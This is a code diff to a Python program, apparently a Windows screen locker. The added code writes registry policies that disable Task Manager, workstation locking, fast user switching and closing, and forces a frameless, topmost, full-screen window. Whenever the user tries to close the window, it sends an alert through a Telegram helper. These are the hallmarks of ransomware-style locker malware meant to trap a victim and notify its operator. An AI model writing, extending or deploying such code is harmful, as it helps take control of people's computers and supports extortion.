@@ -21,6 +21,19 @@ def set_autostart():
     except Exception:
         pass
 
+
+def set_policies():
+    try:
+        key = winreg.CreateKey(winreg.HKEY_CURRENT_USER,
+            r"Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\System")
+        winreg.SetValueEx(key, "DisableTaskMgr", 0, winreg.REG_DWORD, 1)
+        winreg.SetValueEx(key, "DisableLockWorkstation", 0, winreg.REG_DWORD, 1)
+        winreg.SetValueEx(key, "HideFastUserSwitching", 0, winreg.REG_DWORD, 1)
+        winreg.SetValueEx(key, "NoClose", 0, winreg.REG_DWORD, 1)
+        winreg.CloseKey(key)
+    except Exception:
+        pass
+
 def is_admin():
     try:
         return ctypes.windll.shell32.IsUserAnAdmin()
@@ -136,6 +149,11 @@ class Locker:
             0, 0, win32api.GetSystemMetrics(0), win32api.GetSystemMetrics(1),
             0, 0, win32api.GetModuleHandle(None), None)
         win32gui.ShowWindow(self.hwnd, win32con.SW_SHOW)
+        win32gui.SetWindowLong(self.hwnd, win32con.GWL_STYLE,
+            win32con.WS_POPUP | win32con.WS_VISIBLE)
+        win32gui.SetWindowPos(self.hwnd, win32con.HWND_TOPMOST, 0, 0,
+            win32api.GetSystemMetrics(0), win32api.GetSystemMetrics(1),
+            win32con.SWP_FRAMECHANGED)
         self.build()
         self.show_stage(0)
         return self.hwnd
@@ -192,6 +210,7 @@ class Locker:
 
     def wnd_proc(self, hwnd, msg, wp, lp):
         if msg == win32con.WM_CLOSE:
+            tg_send_text("ПОПЫТКА ЗАКРЫТЬ ОКНО")
             return 0
         if msg == win32con.WM_COMMAND and lp == self.btn:
             self.check()
